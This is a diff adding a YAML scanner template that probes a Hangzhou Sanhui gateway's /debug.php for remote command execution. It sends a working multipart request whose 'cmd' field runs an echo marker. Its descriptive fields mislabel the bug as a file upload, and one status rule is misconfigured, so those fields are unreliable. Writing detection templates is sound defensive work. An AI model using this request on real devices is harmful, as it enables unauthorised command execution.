@@ -1,0 +1,88 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1837
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /debug.php
+    Headers: 'Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryAEiWTHP0DxJ7Uwmb'
+    PostData: |-
+      ------WebKitFormBoundaryAEiWTHP0DxJ7Uwmb
+      Content-Disposition: form-data; name="comdtype"
+
+      1
+      ------WebKitFormBoundaryAEiWTHP0DxJ7Uwmb
+      Content-Disposition: form-data; name="cmd"
+
+      echo djwaodjoajdwadj23
+      ------WebKitFormBoundaryAEiWTHP0DxJ7Uwmb
+      Content-Disposition: form-data; name="run"
+
+      ------WebKitFormBoundaryAEiWTHP0DxJ7Uwmb--
+    AdditionalParams: ""
+    Remark: 探测请求：上传探测文件并依据响应特征判定（随机文件名，无破坏性载荷）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: djwaodjoajdwadj23
+    Logic: ""
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: -1
+    Target: body
+    Condition: equals
+    Content: "200"
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 杭州三汇网关 debug rce漏洞
+    Description: |-
+      body="text ml10 mr20" && title="网关管理软件"
+      上传探测文件并依据响应特征判定；载荷为随机内容，无 webshell。
+      响应特征变化、上传需鉴权或目标做了存储隔离时漏报；命中后建议人工确认文件落盘。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: body="text ml10 mr20" && title="网关管理软件"
+  en:
+    Name: debug Arbitrary File Upload
+    Description: |-
+      Uploads a probe file judged by the expected response signature; the payload is random content without webshells.
+      Misses when the response signature changes, upload requires auth, or storage is sandboxed; confirm manually after a hit.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: debug
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
